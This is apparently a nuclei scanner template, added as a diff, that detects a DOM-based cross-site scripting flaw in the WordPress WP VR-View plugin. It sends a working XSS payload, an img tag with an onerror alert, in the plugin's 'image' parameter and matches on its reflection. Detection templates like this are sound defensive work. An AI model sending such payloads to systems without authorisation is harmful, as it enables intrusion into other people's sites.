@@ -1,0 +1,50 @@
+id: wp-vr-view-xss
+name: WP VR-View Plugin - Cross-Site Scripting
+author: ritikchaddha
+severity: high
+description: While testing the VRView web application, we discovered a DOM Based Cross-Site Scripting Vulnerability in the handling of errors through an inappropriate use of the "innerHTML" property. The use of this property must be combined with the encoding of the data before it is used for data assignment, and in this case, it wasn't used safely.
+tags:
+- wp
+- wp-plugin
+- wordpress
+- wp-vr-view
+- xss
+- vuln
+- nuclei
+references:
+- https://blog.mindedsecurity.com/2018/04/dom-based-cross-site-scripting-in.html
+info:
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /wp-content/plugins/wp-vr-view/asset/?image=<img%20src=x%20onerror=alert(document.domain)> HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <img src=x onerror=alert(document.domain)>
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "/wp-content/plugins/wp-vr-view")
